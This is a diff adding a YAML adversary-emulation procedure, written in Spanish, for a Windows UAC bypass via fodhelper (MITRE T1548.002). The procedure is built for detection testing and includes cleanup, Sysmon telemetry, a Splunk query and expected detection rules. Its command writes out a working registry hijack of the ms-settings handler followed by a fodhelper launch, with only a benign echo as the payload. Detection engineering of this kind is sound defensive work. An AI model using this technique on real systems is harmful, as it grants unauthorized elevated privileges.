@@ -1,0 +1,36 @@
+# T1548.002 - Bypass de UAC via fodhelper
+# Procedimiento de fase 2. Benigno, en laboratorio autorizado. El marcador viaja
+# en la linea de comandos (Sysmon EID 1) para correlacion de nivel 1.
+id: proc-uac-fodhelper
+version: 1.0.0
+technique_id: T1548.002
+tactics: [privilege-escalation]
+name: 'Bypass de UAC via fodhelper'
+description: 'Bypass de UAC via fodhelper (emulacion benigna, marcador en la linea de comandos).'
+platform: windows
+executor: powershell
+risk: R3
+source: propio
+license: interno
+command: |
+  Write-Output "aidversary-run:{marker}"
+  cmd /c reg add "HKCU\Software\Classes\ms-settings\Shell\Open\command" /ve /d "cmd /c echo aidversary-run:{marker}" /f & reg add "HKCU\Software\Classes\ms-settings\Shell\Open\command" /v DelegateExecute /t REG_SZ /f & fodhelper.exe
+cleanup: |
+  Write-Output "aidversary-run:{marker}"
+  cmd /c reg delete "HKCU\Software\Classes\ms-settings\Shell\Open\command" /f
+cleanup_verify: 'cmd /c reg query "HKCU\Software\Classes\ms-settings\Shell\Open\command"'
+requires:
+  - 'ejecucion(evildev, jdoe)'
+provides:
+  - 'elevacion(evildev)'
+telemetry:
+  - description: 'Creacion de proceso con el marcador: fodhelper'
+    logsource: sysmon
+    event_id: 1
+    indicators: ['{marker}', 'fodhelper']
+    native_query:
+      splunk: 'search index={index} {host} EventCode=1 "{marker}" fodhelper'
+expected_detections:
+  - rule_name: 'AIDV UAC Bypass fodhelper'
+    technique_id: T1548.002
+    description: 'Deteccion de Bypass de UAC via fodhelper.'
